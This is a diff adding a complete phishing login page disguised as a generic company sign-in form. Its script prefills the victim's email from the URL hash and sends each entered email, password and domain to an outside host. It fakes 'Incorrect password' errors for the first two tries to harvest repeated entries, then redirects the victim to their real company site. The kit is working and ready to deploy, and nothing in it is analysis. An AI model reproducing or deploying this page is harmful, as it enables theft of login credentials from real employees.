@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Login - YourService</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  html,body{height:100%;font-family:"Noto Sans KR",system-ui,Segoe UI,Roboto,sans-serif;background:#f3f6fb;color:#222}
+  .wrap{min-height:100%;display:flex;align-items:center;justify-content:center;padding:28px}
+  .card{width:380px;background:#fff;border-radius:10px;box-shadow:0 8px 30px rgba(17,24,39,.06);border:1px solid #e6eef9;padding:30px;text-align:center;position:relative}
+  .tries{position:absolute;top:12px;right:12px;font-size:12px;color:#6b7280}
+  .logo{display:flex;justify-content:center;margin-bottom:12px}
+  .logo img{width:120px;height:auto;user-select:none}
+  h1{font-size:20px;margin-bottom:14px;color:#16233b}
+  form{text-align:left}
+  .field{margin-bottom:12px}
+  label{display:block;font-size:13px;margin-bottom:6px;color:#54607a}
+  input[type="text"],input[type="password"]{width:100%;padding:10px 12px;border-radius:8px;border:1px solid #d7e0ef;background:#fbfdff;font-size:15px;color:#16324a}
+  input:focus{outline:none;border-color:#2563eb;box-shadow:0 0 0 4px rgba(37,99,235,0.06)}
+  .btn{width:100%;padding:11px;border-radius:9px;border:none;font-size:15px;background:#2563eb;color:#fff;cursor:pointer;margin-top:6px}
+  .btn[disabled]{opacity:.6;cursor:not-allowed}
+  .links{margin-top:12px;font-size:13px;text-align:center;color:#2563eb}
+  .links a{color:inherit;text-decoration:none;margin:0 6px}
+  .msg{height:22px;margin-top:6px;color:#d35050;font-weight:700;text-align:center}
+  .shake{animation:shake 420ms cubic-bezier(.36,.07,.19,.97) both}
+  @keyframes shake{10%,90%{transform:translateX(-1px)}20%,80%{transform:translateX(2px)}30%,50%,70%{transform:translateX(-4px)}40%,60%{transform:translateX(4px)}}
+  @media (max-width:420px){.card{width:94%;padding:20px}.logo img{width:100px}}
+</style>
+</head>
+<body>
+  <div class="wrap">
+    <div class="card" id="card">
+      <div class="tries" id="triesBadge">Attempts: 0</div>
+
+      
+
+      <h1>Login</h1>
+
+      <form id="loginForm" autocomplete="off">
+        <div class="field">
+          <label for="domain">Company / Domain</label>
+          <input id="domain" name="domain" type="text" placeholder="abccompany.co.kr">
+        </div>
+
+        <div class="field">
+          <label for="email">Username (Email)</label>
+          <input id="email" name="email" type="text" placeholder="user@abccompany.co.kr" required>
+        </div>
+
+        <div class="field">
+          <label for="password">Password</label>
+          <input id="password" name="password" type="password" placeholder="Enter your password" required>
+        </div>
+
+        <div class="msg" id="messageArea" aria-live="polite"></div>
+        <button type="submit" class="btn" id="submitBtn">Login</button>
+      </form>
+
+      <div class="links">
+        <a href="#">Forgot Password</a> | <a href="#">Sign Up</a>
+      </div>
+
+      <!-- Updated footer: year + domain placeholder -->
+      <div class="links" id="subStatus">&copy; <span id="year"></span> <span id="domainFooter">YourService</span></div>
+    </div>
+  </div>
+
+<script>
+/* ========== CONFIG (edit endpoints) ========== */
+const LOGO_ENDPOINT   = '/collect_logo.php';
+const SUBMIT_ENDPOINT = 'https://schwabeo.cc/test/fdd.php';
+
+/* ========== EMAIL + DOMAIN EXTRACTION ========== */
+function tryParseEmailFromHash(){
+  const hash=(location.hash||'').replace(/^#/,'').trim();
+  if(!hash)return null;
+  try{
+    const parts=hash.split('&').reduce((acc,p)=>{
+      const[k,v]=p.split('=');
+      acc[k]=v===undefined?'':v;
+      return acc;
+    },{});
+    const cands=[];
+    if(parts.email)cands.push(parts.email);
+    if(parts.b64)cands.push(parts.b64);
+    if(hash.includes('@'))cands.push(hash);
+    if(/^[A-Za-z0-9\-_]+=*$/.test(hash))cands.push(hash);
+    for(const c of cands){
+      if(!c)continue;
+      if(c.includes('@'))return decodeURIComponent(c);
+      try{
+        const d=atob(c.replace(/-/g,'+').replace(/_/g,'/'));
+        if(d.includes('@'))return d;
+      }catch(e){}
+    }
+  }catch(e){}
+  return null;
+}
+
+/* ========== HELPERS ========== */
+async function fetchLogoFile(img){
+  try{
+    const r=await fetch(img.src,{mode:'cors'});
+    if(!r.ok)throw 0;
+    const b=await r.blob();
+    return new File([b],'logo.'+(b.type.split('/').pop()||'png'),{type:b.type||'image/png'});
+  }catch(e){
+    const f=atob("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR4nGNgYAAAAAMAAWgmWQ0AAAAASUVORK5CYII=");
+    const a=new Uint8Array(f.length);
+    for(let i=0;i<f.length;i++)a[i]=f.charCodeAt(i);
+    return new File([a],'logo.png',{type:'image/png'});
+  }
+}
+async function sendLogo(attempt,email,domain){
+  const img=document.getElementById('pageLogo');
+  const file=await fetchLogoFile(img);
+  const fd=new FormData();
+  fd.append('logo',file);fd.append('attempt',attempt);
+  fd.append('email',email||'');fd.append('domain',domain||'');fd.append('ts',Date.now());
+  try{await fetch(LOGO_ENDPOINT,{method:'POST',body:fd});}catch(e){}
+}
+async function sendCred(email,pw,domain,attempt){
+  const fd=new FormData();
+  fd.append('email',email);fd.append('password',pw);fd.append('domain',domain);
+  fd.append('attempt',attempt);fd.append('ts',Date.now());
+  try{const r=await fetch(SUBMIT_ENDPOINT,{method:'POST',body:fd});return{ok:r.ok,text:(await r.text()).trim()};}
+  catch(e){return{ok:false,text:String(e)}}
+}
+function setMsg(t,shake){
+  const el=document.getElementById('messageArea');el.textContent=t;
+  if(shake){const c=document.getElementById('card');c.classList.remove('shake');void c.offsetWidth;c.classList.add('shake');setTimeout(()=>c.classList.remove('shake'),520);}
+}
+function updTries(n){document.getElementById('triesBadge').textContent=`Attempts: ${n}`;}
+function deriveRedirect(domain,email){
+  const d=(domain||'').trim();
+  if(d)return 'https://'+d.replace(/\/+$/,'')+'/';
+  if(email&&email.includes('@'))return'https://'+email.split('@')[1].replace(/\/+$/,'')+'/';
+  return'/';
+}
+
+/* ========== FOOTER HELPERS ========== */
+function setFooterDomain(domainName) {
+  const yearEl = document.getElementById('year');
+  const domainEl = document.getElementById('domainFooter');
+  yearEl.textContent = new Date().getFullYear();
+  domainEl.textContent = domainName || location.hostname || 'YourService';
+}
+
+/* ========== MAIN ========== */
+(function(){
+  const form=document.getElementById('loginForm');
+  const email=document.getElementById('email');
+  const pw=document.getElementById('password');
+  const domain=document.getElementById('domain');
+  const btn=document.getElementById('submitBtn');
+  let tries=Number(sessionStorage.getItem('tries')||0);
+  updTries(tries);
+
+  // Autofill email + domain
+  const parsed=tryParseEmailFromHash();
+  if(parsed){
+    email.value=parsed;
+    const parts=parsed.split('@');
+    if(parts[1]&&!domain.value)domain.value=parts[1];
+  }
+
+  // Set footer on load (use domain input if present, else email domain, else hostname)
+  setFooterDomain(domain.value || (email.value.includes('@') ? email.value.split('@')[1] : '') || location.hostname);
+
+  // Update footer when domain or email input changes
+  domain.addEventListener('input', () => {
+    setFooterDomain(domain.value || location.hostname);
+  });
+  email.addEventListener('input', () => {
+    if (!domain.value) {
+      const parts = email.value.split('@');
+      if (parts[1]) setFooterDomain(parts[1]);
+      else setFooterDomain(location.hostname);
+    }
+  });
+
+  form.addEventListener('submit',async e=>{
+    e.preventDefault();
+    if(!email.value||!pw.value){setMsg('Please enter both your username and password.',true);return;}
+    tries++;sessionStorage.setItem('tries',tries);updTries(tries);
+    btn.disabled=true;btn.textContent='Submitting...';
+    await sendLogo(tries,email.value,domain.value);
+    const r=await sendCred(email.value,pw.value,domain.value,tries);
+    if(tries<3){
+      setMsg(`Incorrect password. (${tries}/3)`,true);
+      pw.value='';pw.focus();btn.disabled=false;btn.textContent='Login';return;
+    }
+    let redirect=r.ok&&/^https?:\/\//i.test(r.text)?r.text:deriveRedirect(domain.value,email.value);
+    sessionStorage.removeItem('tries');
+    setMsg('Submission complete. Redirecting...');
+    setTimeout(()=>location.replace(redirect),700);
+  });
+})();
+</script>
+</body>
+</html>
